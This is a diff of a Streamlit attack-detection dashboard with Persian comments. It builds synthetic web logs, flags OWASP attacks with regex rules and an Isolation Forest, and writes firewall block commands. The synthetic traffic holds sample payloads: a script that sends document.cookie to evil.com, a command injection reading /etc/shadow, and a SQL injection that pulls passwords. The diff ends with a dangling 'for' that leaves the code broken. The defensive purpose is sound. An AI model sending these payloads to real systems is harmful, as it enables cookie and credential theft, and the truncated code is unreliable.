@@ -136,13 +136,6 @@ st.markdown("""
     }
 </style>
 """, unsafe_allow_html=True)
-    .stTabs [aria-selected="true"] {
-        background-color: #10b981 !important;
-        color: #0b132b !important;
-        font-weight: 800 !important;
-    }
-</style>
-""", unsafe_allow_html=True)
 
 # ---------------------------------------------------------
 # 2. توابع تولید لاگ جامع و پارسر لاگ واقعی Apache / Nginx
@@ -159,13 +152,11 @@ COUNTRY_POOL = [
 ]
 
 def generate_realistic_traffic(n_rows=350):
-    """تولید ترافیک واقعی شامل کاربران عادی + انواع حملات OWASP + ناهنجاری‌های ناشناخته Zero-Day"""
     now = datetime.now()
     records = []
     
     normal_paths = ["/index.html", "/api/v1/products", "/about", "/login", "/dashboard", "/assets/main.css", "/contact"]
     
-    # تولید ترافیک عادی (حدود 78%)
     for i in range(int(n_rows * 0.78)):
         iso, country, base_ip = random.choice(COUNTRY_POOL[:4])
         ip = f"{base_ip.rsplit('.', 1)[0]}.{random.randint(10, 240)}"
@@ -182,7 +173,6 @@ def generate_realistic_traffic(n_rows=350):
             "req_rate": random.randint(1, 6)
         })
         
-    # تولید حملات متنوع OWASP و رفتارهای ناشناخته (حدود 22%)
     attack_scenarios = [
         ("SQL Injection (OWASP A03)", "GET", "/api/v1/products?id=1' UNION SELECT username,password FROM users--", 500, 1200, 15),
         ("XSS Attack (OWASP A03)", "GET", "/search?q=<script>fetch('http://evil.com/steal?c='+document.cookie)</script>", 403, 950, 12),
@@ -190,7 +180,6 @@ def generate_realistic_traffic(n_rows=350):
         ("Command Injection (OWASP A03)", "POST", "/ping?host=127.0.0.1;cat /etc/shadow", 500, 820, 14),
         ("Brute-Force Auth (OWASP A07)", "POST", "/login?user=admin&pass=123456", 401, 410, 45),
         ("Directory/Port Scan", "GET", "/.env", 404, 320, 60),
-        # حمله روز صفر (Zero-Day) بدون امضای کلاسیک اما با رفتار غیرعادی شدید در حجم داده و نرخ درخواست
         ("Zero-Day / Behavioral Anomaly", "POST", "/api/v2/sync_telemetry_bin", 200, 98500, 120),
         ("Zero-Day / Data Exfiltration", "GET", "/api/v1/export_stream?token=valid_sess", 200, 145000, 95)
     ]
@@ -223,10 +212,8 @@ def generate_realistic_traffic(n_rows=350):
     return df
 
 def parse_uploaded_server_log(uploaded_file):
-    """پارسر استاندارد برای فایل‌های لاگ واقعی Apache و Nginx"""
     content = uploaded_file.getvalue().decode("utf-8", errors="ignore")
     lines = content.splitlines()
-    # الگوی استاندارد Combined Log Format
     log_pattern = re.compile(
         r'(?P<ip>\d+\.\d+\.\d+\.\d+)\s+-\s+-\s+\[(?P<time>[^\]]+)\]\s+"(?P<method>\w+)\s+(?P<path>[^\s]+)\s+[^"]+"\s+(?P<status>\d{3})\s+(?P<bytes>\d+|-)'
     )
@@ -264,7 +251,6 @@ def run_hybrid_detection(df, contamination=0.15):
     if df.empty:
         return df
     
-    # لایه 1: تشخیص جامع مبتنی بر الگوهای OWASP Top 10
     owasp_rules = [
         ("SQL Injection (OWASP A03)", r"(union\s+select|select\s+.*from|or\s+1=1|drop\s+table|--|\bor\b.*=)"),
         ("XSS Attack (OWASP A03)", r"(<script>|javascript:|onerror=|onload=|document\.cookie|alert\()"),
@@ -284,14 +270,12 @@ def run_hybrid_detection(df, contamination=0.15):
 
     df["owasp_detection"] = df.apply(classify_owasp, axis=1)
     
-    # لایه 2: یادگیری ماشین بدون نظارت (Isolation Forest) برای کشف هر نوع حمله ناشناخته (Zero-Day)
     features = df[["status", "bytes", "req_rate"]].copy()
     features["path_len"] = df["path"].astype(str).apply(len)
     
     model = IsolationForest(n_estimators=100, contamination=contamination, random_state=42)
-    df["ml_score"] = model.fit_predict(features)  # -1 یعنی ناهنجاری، 1 یعنی عادی
+    df["ml_score"] = model.fit_predict(features)
     
-    # ترکیب نتایج دو لایه
     def final_verdict(row):
         if row["owasp_detection"] != "Normal":
             return row["owasp_detection"], "OWASP Signature", "Critical"
@@ -339,7 +323,6 @@ with st.sidebar:
         ["Windows Server / Windows 10-11 (PowerShell)", "Linux Ubuntu/Debian (UFW)", "Linux Enterprise (iptables)"]
     )
 
-# بارگذاری و پردازش داده‌ها
 if data_source == "آپلود فایل لاگ واقعی سرور (Apache/Nginx)" and uploaded_file is not None:
     raw_df = parse_uploaded_server_log(uploaded_file)
     if raw_df.empty:
@@ -369,7 +352,7 @@ st.markdown(f"""
 """, unsafe_allow_html=True)
 
 # ---------------------------------------------------------
-# 6. کارت‌های شاخص کلیدی (Summary KPIs) مشابه داشبورد Splunk
+# 6. کارت‌های شاخص کلیدی (Summary KPIs)
 # ---------------------------------------------------------
 total_events = len(df)
 total_threats = len(threats_df)
@@ -426,7 +409,6 @@ tab1, tab2, tab3, tab4 = st.tabs([
     "📑 لاگ‌های خام و گزارش‌گیری"
 ])
 
-# === تب اول: نمای گرافیکی مشابه تصویر Splunk ===
 with tab1:
     left_col, right_col = st.columns([1.15, 1])
     
@@ -463,7 +445,6 @@ with tab1:
         g1, g2 = st.columns(2)
         
         with g1:
-            # نمودار حلقه‌ای نسبت ترافیک سالم به آلوده (مشابه نمودار 63% در تصویر Splunk)
             safe_pct = round(((total_events - total_threats) / max(total_events, 1)) * 100, 1)
             fig_health = go.Figure(data=[go.Pie(
                 labels=["Normal Traffic", "Malicious / Anomaly"],
@@ -485,7 +466,6 @@ with tab1:
             st.plotly_chart(fig_health, use_container_width=True)
             
         with g2:
-            # نمودار حلقه‌ای تفکیک نوع حملات
             if not threats_df.empty:
                 attack_counts = threats_df["attack_type"].value_counts().reset_index()
                 attack_counts.columns = ["Type", "Count"]
@@ -529,7 +509,6 @@ with tab1:
         )
         st.plotly_chart(fig_line, use_container_width=True)
 
-# === تب دوم: تحلیل همبستگی رویدادها (Event Correlation) ===
 with tab2:
     st.markdown("### 🔗 موتور همبستگی رویدادها (Multi-Stage Attack Correlation)")
     st.write("این بخش مهاجمانی را شناسایی می‌کند که به جای یک درخواست تصادفی، چندین بردار حمله مختلف (مثلاً اسکن اولیه + تزریق کد + رفتار Zero-Day) را به صورت زنجیره‌ای اجرا کرده‌اند.")
@@ -551,7 +530,6 @@ with tab2:
     else:
         st.info("موردی برای تحلیل همبستگی یافت نشد.")
 
-# === تب سوم: ماژول واکنش خودکار SOAR و تولید دستور فایروال ===
 with tab3:
     st.markdown("### 🛡️ مرکز واکنش خودکار به حوادث (SOAR Playbook & Firewall Rules)")
     st.write(f"دستورات مسدودسازی آماده اجرا برای سیستم‌عامل انتخاب‌شده: **{target_os}**")
@@ -560,37 +538,4 @@ with tab3:
         malicious_ips = threats_df["ip"].unique().tolist()
         commands = []
         
-        for ip in malicious_ips:
-            if "Windows" in target_os:
-                commands.append(f'New-NetFirewallRule -DisplayName "SIEM_Block_{ip}" -Direction Inbound -RemoteAddress {ip} -Action Block')
-            elif "UFW" in target_os:
-                commands.append(f"sudo ufw deny from {ip} to any")
-            else:
-                commands.append(f"sudo iptables -A INPUT -s {ip} -j DROP")
-                
-        script_text = "\n".join(commands)
-        st.code(script_text, language="powershell" if "Windows" in target_os else "bash")
-        
-        st.download_button(
-            label="📥 دانلود فایل اسکریپت مسدودسازی فایروال",
-            data=script_text,
-            file_name="block_attackers.ps1" if "Windows" in target_os else "block_attackers.sh",
-            mime="text/plain"
-        )
-    else:
-        st.success("هیچ IP مهاجمی برای مسدودسازی وجود ندارد.")
-
-# === تب چهارم: لاگ‌های کامل و خروجی مدیریتی ===
-with tab4:
-    st.markdown("### 📑 کاوشگر کامل رویدادها (Log Explorer)")
-    filter_option = st.selectbox("فیلتر نمایش لاگ‌ها:", ["فقط تهدیدات و ناهنجاری‌ها", "تمام ترافیک شبکه"])
-    view_df = threats_df if filter_option == "فقط تهدیدات و ناهنجاری‌ها" else df
-    st.dataframe(view_df.drop(columns=["time_bucket"], errors="ignore"), use_container_width=True)
-    
-    csv_data = view_df.to_csv(index=False).encode("utf-8")
-    st.download_button(
-        label="📊 دانلود گزارش کامل تحلیلی (CSV / Excel)",
-        data=csv_data,
-        file_name=f"SIEM_Security_Report_{datetime.now().strftime('%Y%m%d_%H%M')}.csv",
-        mime="text/csv"
-    )
+        for
